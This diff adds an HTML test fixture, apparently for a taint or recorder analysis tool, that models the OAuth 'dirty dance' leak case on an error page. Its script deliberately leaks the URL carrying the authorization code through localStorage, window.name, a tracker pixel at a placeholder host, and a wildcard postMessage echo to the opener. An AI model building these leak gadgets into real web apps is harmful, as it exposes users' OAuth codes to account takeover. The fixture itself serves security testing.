@@ -1,0 +1,29 @@
+<!doctype html><html><body>
+<h1>Demo app — dirty dance, LEAK case (error page)</h1>
+<p>Non-happy path: the IdP redirected here with a live code in the URL
+(invalid state / response-type switch) and the RP rendered this error
+page instead of consuming it. Every gadget below leaks location.href.</p>
+<script>
+// DIRTY DANCE — LEAK CASE. Gadgets (Detectify 2022):
+// (3) analytics storage: last-url persisted in localStorage on load;
+// (2a) window.name carrier: the URL is written into window.name;
+// (3/Referer) analytics pixel: the URL goes into a third-party
+// subresource URL; (1) weak postMessage listener: on a trigger message
+// it echoes location.href to any opener with '*'. The echo posts back
+// via window.opener rather than event.source: the JS recorder's
+// postMessage wrapper makes MessageEvent.source the target window
+// itself (incumbent-realm rule — see recorder.js), so an event.source
+// echo would reply to this page instead of the opener under
+// instrumentation. The leak modelled is identical (wildcard echo of
+// the credential-bearing URL to the opener); the static fixture
+// (fixtures/taint/18-url-echo-send) keeps the event.source form, which
+// static analysis reads exactly.
+localStorage.setItem('last-url', window.location.href);
+window.name = JSON.stringify({ url: window.location.href });
+const img = new Image();
+img.src = 'https://tracker.example.invalid/pixel?u=' + encodeURIComponent(window.location.href);
+window.addEventListener('message', (event) => {
+  if (!event.data || event.data.type !== 'sdk-load-embed') return;
+  window.opener.postMessage({ url: window.location.href }, '*');
+});
+</script></body></html>
